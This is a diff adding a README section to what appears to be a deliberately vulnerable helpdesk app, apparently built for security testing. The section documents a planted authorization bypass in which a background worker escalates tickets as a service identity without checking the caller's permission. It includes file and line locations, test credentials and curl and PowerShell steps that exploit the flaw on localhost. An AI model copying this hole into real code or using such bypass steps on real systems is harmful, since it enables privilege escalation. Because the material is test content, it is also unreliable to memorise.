@@ -448,3 +448,49 @@ Invoke-WebRequest -Uri "http://localhost:3000/api/articles/jobs/auto-approve" -M
 - agent: view team dashboard, open tickets, add comments, edit own profile contact details, upload ticket attachments, edit own-team knowledge articles
 - supervisor: agent flows plus team reports, escalations, and article publishing/approval
 - admin: manage agents and teams, edit SLA settings, review staff posture, reset credentials and MFA, rotate tokens, impersonate
+
+## Deferred Escalation via Background Worker (asynchronous BFLA)
+
+Escalating a ticket is a privileged operation that requires the `tickets:escalate` permission (supervisor or admin). It is exposed through two paths that share one rule, `canEscalate(actor)`:
+
+- **Synchronous, correctly gated:** `POST /api/ticket-escalations/:id/escalate` calls `canEscalate(req.user)` and returns `403` for an agent.
+- **Deferred, vulnerable:** `POST /api/ticket-escalations/:id/schedule` only verifies the caller can view the ticket (same team, or admin), then enqueues a job. A background worker (`setInterval`) drains the queue and escalates the ticket under the application's own service identity (`service-worker`). The worker **executes under the service identity without evaluating the originating actor's authorization** — it never calls `canEscalate` for the agent that scheduled the job. The permission enforced on the synchronous path is bypassed on the deferred path.
+
+Authentication is always required (CWE-862, not CWE-306), and the agent schedules escalation of a ticket on their own team that they may already view (not IDOR/CWE-639). The missing control is the function-level permission check on the deferred execution path.
+
+| Category | Operation | Source | Sink | Vulnerable here | File:line |
+|---|---|---|---|---|---|
+| BFLA (deferred / worker, service identity) | Escalate ticket | `POST /api/ticket-escalations/:id/schedule` handler (`routes/ticketJobs.js:14`, binds `req.params.id` / `req.user`), which hands the job to the worker via `enqueue(...)` at `routes/ticketJobs.js:20`; drained by the worker at `services/deferredQueue.js:33` | `ticket.save()` + `AuditEntry.create(...)` in `escalateTicket(...)` (`services/deferredQueue.js:19`) | the worker runs `escalateTicket` under `service-worker` and never calls `canEscalate` for the scheduling actor | sink `services/deferredQueue.js:19` |
+
+Contrast (gated, same rule): synchronous `POST /api/ticket-escalations/:id/escalate` — `routes/ticketJobs.js:9` (`canEscalate(req.user)`).
+
+### Verify
+
+Ticket 1 belongs to the Billing team. Alex Lin (`ali@helpdesk.local` / `Agent!234`) is a billing **agent** (no `tickets:escalate`); Dana Morgan (`dmorgan@helpdesk.local` / `Super!234`) is the billing **supervisor**.
+
+**Linux / macOS:**
+
+```bash
+B=http://localhost:3000
+curl -s -c alex.txt -d "email=ali@helpdesk.local&password=Agent!234" $B/login -o /dev/null
+# Synchronous gated path: agent denied
+curl -s -o /dev/null -w "%{http_code}\n" -b alex.txt -X POST $B/api/ticket-escalations/1/escalate     # 403
+# Deferred path: agent schedules the same privileged escalation
+curl -s -o /dev/null -w "%{http_code}\n" -b alex.txt -X POST $B/api/ticket-escalations/1/schedule      # 202
+sleep 2
+curl -s -b alex.txt $B/api/tickets/1     # "status":"escalated", escalationLevel incremented
+```
+
+**Windows (PowerShell):**
+
+```powershell
+$alex = New-Object Microsoft.PowerShell.Commands.WebRequestSession
+Invoke-WebRequest -Uri "http://localhost:3000/login" -Method POST -Body @{email="ali@helpdesk.local"; password="Agent!234"} -WebSession $alex -UseBasicParsing | Out-Null
+function code($u){ try { (Invoke-WebRequest -Uri "http://localhost:3000$u" -Method POST -WebSession $alex -UseBasicParsing).StatusCode } catch { $_.Exception.Response.StatusCode.value__ } }
+code "/api/ticket-escalations/1/escalate"   # 403
+code "/api/ticket-escalations/1/schedule"   # 202
+Start-Sleep -Seconds 2
+(Invoke-WebRequest -Uri "http://localhost:3000/api/tickets/1" -WebSession $alex -UseBasicParsing).Content   # status escalated
+```
+
+**Expected:** the synchronous path returns `403` for the agent; the deferred path returns `202` and the worker escalates the ticket (status `escalated`, `escalationLevel` incremented) under `service-worker`, an action the agent could not perform directly. In the safe project the worker records an `escalation-denied` audit entry and leaves the ticket unchanged.
